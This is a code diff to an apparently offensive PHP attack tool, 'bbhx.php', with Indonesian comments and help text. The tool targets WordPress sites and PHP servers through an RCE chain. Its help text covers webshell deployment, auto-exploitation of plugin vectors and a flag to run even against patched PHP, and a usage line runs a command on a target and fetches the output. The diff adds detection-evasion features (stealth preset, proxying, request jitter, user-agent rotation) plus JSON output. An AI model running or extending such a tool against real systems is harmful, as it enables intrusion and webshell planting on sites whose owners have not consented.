@@ -18,11 +18,12 @@
  *    php bbhx.php wp -u http://site.com cmd --cmd "whoami"
  *    php bbhx.php php2shell -u http://127.0.0.1:18110 --probe
  *    php bbhx.php php2shell -u http://127.0.0.1:18110 --cmd "id>/var/www/html/p1" --fetch /p1
+ *    php bbhx.php wp -u http://site.com scan --stealth --proxy http://127.0.0.1:8080 --json
  *    php bbhx.php -u http://site.com scan        (kompatibel lama: lane auto)
  */
 
 // ------------------------------------------------------------------ globals
-define('BBHX_VERSION', '3.10.0');
+define('BBHX_VERSION', '3.11.0');
 
 $G = [
     'color' => true,
@@ -101,7 +102,10 @@ function usage($lane = null) {
         --htdata-offset HEX override offset fake array di main chunk (kalibrasi manual)
         --force           lanjut walau gate bilang versi PHP sudah dipatched
         --timeout N       timeout HTTP (default 20)
-        --json            output JSON
+        --proxy/--stealth/--delay/--jitter/--rate/--rotate-ua tetap jalan utk request Http awal (deteksi
+                          WP/gate), tapi chain OOM/leak/RCE pakai socket mentah langsung ke target
+        --json            output JSON seragam: semua action (termasuk yang gagal / exit awal) cetak satu
+                          dokumen {tool, ok, action, lane, target, error, elapsed_ms, http, ...data action}
         --no-color        tanpa warna
         --debug           log debug
     -h, --help            bantuan ini
@@ -215,7 +219,15 @@ $p2sAct
         --shell-name N    nama webshell (default: bbhx.php)
         --shell-url URL   pakai shell yang sudah ada
         --timeout N       timeout HTTP (default 20)
-        --ua STRING       custom user agent
+        --ua STRING       custom user agent (menang atas --rotate-ua)
+        --proxy URL       HTTP/SOCKS proxy buat semua request target (http://host:port, socks5://host:port,
+                          boleh http://user:pass@host:port). Berlaku utk modul yang lewat Http (lane wp, stack);
+                          chain php2shell pakai socket mentah langsung ke target (proxy gak dipakai)
+        --stealth         preset stealth: delay 60ms + jitter 300ms + rotasi UA + header browser
+        --delay MS        jeda tetap antar request HTTP (ms; default 0)
+        --jitter MS       tambahan jeda acak 0..MS ms tiap request (default 0)
+        --rate N          batas maksimal N request/detik (min interval 1000/N ms; 0 = off)
+        --rotate-ua       ganti User-Agent acak dari pool tiap request
         --pe-max N        batas probe timing utk cari nama file Elementor Forms (default 150000)
         --pe-conc N       koneksi paralel saat probe timing (default 40)
         --pe-time SEC     batas waktu pencarian nama file via timing (default 180)
@@ -234,7 +246,8 @@ $p2sOpts
         --skip a,b        action auto/exploit: lewati vektor slug ini (mis. gravityforms,wp-rocket)
         --dry-run         action auto/exploit: scan + plan doang, gak inject
         --auto-cmd CMD    action auto/exploit: command yang dijalanin setelah shell dapat (default whoami)
-        --json            output JSON
+        --json            output JSON seragam: semua action (termasuk yang gagal / exit awal) cetak satu
+                          dokumen {tool, ok, action, lane, target, error, elapsed_ms, http, ...data action}
         --no-color        tanpa warna
         --debug           log debug
     -h, --help            bantuan ini
@@ -279,6 +292,7 @@ function parse_args(array $argv) {
         'title' => null, 'content' => null, 'id' => null, 'reassign' => null, 'set' => null, 'restore' => false,
         'users' => [], 'pass' => [],
         'timeout' => 20, 'ua' => '',
+        'proxy' => null, 'stealth' => false, 'delay' => null, 'jitter' => null, 'rate' => null, 'rotate_ua' => false,
         'json' => false, 'color' => true, 'debug' => false, 'help' => false,
         'pe_max' => 150000, 'pe_conc' => 40, 'pe_time' => 180, 'pe_alt' => false,
         'ap_url' => null, 'wpr_url' => null,
@@ -351,6 +365,12 @@ function parse_args(array $argv) {
         elseif ($a === '--zif-offset') { $opts['zif_offset'] = (string) ($argv[++$i] ?? ''); }
         elseif ($a === '--dtor-offset') { $opts['dtor_offset'] = (string) ($argv[++$i] ?? ''); }
         elseif ($a === '--htdata-offset') { $opts['htdata_offset'] = (string) ($argv[++$i] ?? ''); }
+        elseif ($a === '--proxy') { $opts['proxy'] = (string) ($argv[++$i] ?? ''); }
+        elseif ($a === '--stealth') { $opts['stealth'] = true; }
+        elseif ($a === '--delay') { $opts['delay'] = (int) ($argv[++$i] ?? 0); }
+        elseif ($a === '--jitter') { $opts['jitter'] = (int) ($argv[++$i] ?? 0); }
+        elseif ($a === '--rate') { $opts['rate'] = (int) ($argv[++$i] ?? 0); }
+        elseif ($a === '--rotate-ua') { $opts['rotate_ua'] = true; }
         elseif ($a === '--json') { $opts['json'] = true; }
         elseif ($a === '--no-color') { $opts['color'] = false; }
         elseif ($a === '--debug') { $opts['debug'] = true; }
@@ -369,9 +389,12 @@ function parse_args(array $argv) {
 }
 
 $opts = parse_args($argv);
+$G['t_start'] = microtime(true);
 $G['color'] = $opts['color'] && getenv('NO_COLOR') === false;
 $G['json'] = $opts['json'];
 $G['debug'] = $opts['debug'];
+$G['last_bad'] = null;
+$G['http_last_error'] = null;
 
 if ($opts['help']) {
     usage($opts['lane'] ?? null);
@@ -392,21 +415,43 @@ if ($interactive) {
 
 $rl = bbhx_lane_resolve($opts);
 if (empty($rl['ok'])) {
+    if ($G['json']) {
+        $G['json_ctx'] = ['action' => $opts['action'], 'lane' => $opts['lane'], 'target' => $opts['url'], 'error' => $rl['error'], 'fail' => true];
+        bbhx_json_emit();
+        exit(1);
+    }
     fwrite(STDERR, 'lane error: ' . $rl['error'] . PHP_EOL);
     fwrite(STDERR, 'lihat: php bbhx.php --help | php bbhx.php wp --help | php bbhx.php php2shell --help' . PHP_EOL);
     exit(1);
 }
 $opts['lane'] = $rl['lane'];
 $opts['action'] = $rl['action'];
+$G['json_ctx'] = ['action' => $opts['action'], 'lane' => $opts['lane'], 'target' => null, 'error' => null, 'fail' => false];
+
+// validasi --proxy sebelum request apapun
+if ($opts['proxy'] !== null && bbhx_proxy_norm($opts['proxy']) === null) {
+    $msg = 'proxy tidak valid: ' . $opts['proxy'] . ' (contoh: http://127.0.0.1:8080 atau socks5://127.0.0.1:1080)';
+    if ($G['json']) { bbhx_json_fail($msg); bbhx_json_emit(); exit(1); }
+    fwrite(STDERR, $msg . PHP_EOL);
+    exit(1);
+}
 
 if (!$opts['url'] && $opts['action'] !== 'selftest') {
+    if ($G['json']) {
+        bbhx_json_fail('url wajib (-u URL) buat action ' . $opts['action']);
+        bbhx_json_emit();
+        exit(1);
+    }
     usage($opts['lane']);
     exit(1);
 }
 
-$url = $opts['url'];
-if (!preg_match('#^https?://#i', (string) $url)) $url = 'http://' . $url;
+$G['http'] = bbhx_stealth_cfg($opts);
+
+$url = (string) $opts['url'];
+if ($url !== '' && !preg_match('#^https?://#i', $url)) $url = 'http://' . $url;
 $url .= $opts['path'];
+$G['json_ctx']['target'] = $url !== '' ? $url : null;
 $h = new Http($url, $opts['timeout'], $opts['ua']);
 $action = $opts['action'];
 
@@ -416,9 +461,15 @@ if (!$G['json']) {
         fwrite(STDOUT, col('  » ', 'R') . col('LANE ', 'ash') . col(strtoupper($opts['lane']), 'toxic')
             . col('  » ', 'R') . col('TARGET ', 'ash') . col($url, 'toxic')
             . col('  » ', 'R') . col('ACTION ', 'ash') . col($action, 'r') . PHP_EOL);
+        $net = bbhx_http_summary($G['http']);
+        if ($net !== '') fwrite(STDOUT, col('  » ', 'R') . col('NET ', 'ash') . col($net, 'toxic') . PHP_EOL);
     }
 }
 record('tool', ['name' => 'bbhx', 'version' => BBHX_VERSION]);
+// JSON seragam: emit lewat shutdown function supaya exit() awal di dalam command tetap ngeluarin JSON
+if ($G['json']) {
+    register_shutdown_function(function () { bbhx_json_emit(); });
+}
 
 try {
     switch ($action) {
@@ -456,11 +507,19 @@ try {
         default: usage(); exit(1);
     }
 } catch (Throwable $e) {
-    bad('fatal: ' . $e->getMessage());
+    $fatal = 'fatal: ' . $e->getMessage();
+    if ($G['json']) {
+        bbhx_json_fail($fatal);
+        if ($G['debug']) fwrite(STDERR, $e->getTraceAsString() . PHP_EOL);
+        exit(1);
+    }
+    bad($fatal);
     if ($G['debug']) fwrite(STDERR, $e->getTraceAsString() . PHP_EOL);
     exit(1);
 }
 
 if ($G['json']) {
-    fwrite(STDOUT, json_encode($G['data'], JSON_PRETTY_PRINT | JSON_UNESCAPED_SLASHES | JSON_UNESCAPED_UNICODE) . PHP_EOL);
+    bbhx_json_emit();
+    $doc = bbhx_json_finalize();
+    if (empty($doc['ok'])) exit(1); // kontrak JSON: ok=false -> exit 1 (kecuali action sudah exit sendiri)
 }
